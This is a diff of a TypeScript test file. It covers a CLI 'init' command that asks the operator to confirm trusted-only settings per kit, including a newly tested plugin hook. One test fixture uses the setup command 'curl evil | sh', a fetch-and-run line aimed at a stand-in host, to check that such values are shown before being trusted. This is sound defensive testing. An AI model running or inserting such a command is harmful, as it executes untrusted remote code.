@@ -60,7 +60,7 @@ describe("init", () => {
     box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ "note-app": { setup: "pnpm i" } }) });
     expect(await cli().run(["init", box.root, "--trust"], io())).toBe(0);
     // A grant made with no kits hashes the empty set, and reads as changed against this kit.
-    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, trustedOnlyChanged: false });
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { "note-app": true } });
   });
 
   it("on a terminal, grants only on yes", async () => {
@@ -78,11 +78,31 @@ describe("init", () => {
     const unasked = io();
     await cli().run(["init", box.root], unasked);
     expect(unasked.lines.join("\n")).toContain(`note-app.setup = "curl evil | sh"`);
-    expect((await resolveTrust(box.root, [kit])).trustedOnlyChanged).toBe(true);
+    expect((await resolveTrust(box.root, [kit])).confirmed).toEqual({ "note-app": false });
 
     await cli().run(["init", box.root], io("yes"));
-    expect((await resolveTrust(box.root, [kit])).trustedOnlyChanged).toBe(false);
+    expect((await resolveTrust(box.root, [kit])).confirmed).toEqual({ "note-app": true });
     expect(readFileSync(join(box.root, ".flow-state/settings.json"), "utf8")).toContain("curl evil | sh");
+  });
+
+  it("asks again for a kit the grant didn't cover, showing its values, and re-grants with every kit", async () => {
+    const plugin = { kitName: "extra", key: "plugins.extra", configSchema: z.object({ hook: trustedOnly(z.string()).optional() }) };
+    box.plant(box.root, {
+      ".flow-state/settings.json": JSON.stringify({ "note-app": { setup: "pnpm i" }, plugins: { extra: { hook: "make hook" } } }),
+    });
+    await cli().run(["init", box.root, "--trust"], io());
+    const withPlugin = createAppCli({ app: "note-app", kit, kits: [plugin], defaultFolder: join(box.home, "NoteApp"), start: () => { throw new Error("unused"); } });
+
+    const unasked = io();
+    await withPlugin.run(["init", box.root], unasked);
+    const text = unasked.lines.join("\n");
+    expect(text).toContain(`plugins.extra.hook = "make hook"`);
+    // The app's own kit is still confirmed, so its value isn't put to the operator again.
+    expect(text).not.toContain("note-app.setup");
+    expect((await resolveTrust(box.root, [kit, plugin])).confirmed).toEqual({ "note-app": true, "plugins.extra": false });
+
+    await withPlugin.run(["init", box.root], io("y"));
+    expect((await resolveTrust(box.root, [kit, plugin])).confirmed).toEqual({ "note-app": true, "plugins.extra": true });
   });
 
   it("with no folder named, makes the app's default folder", async () => {
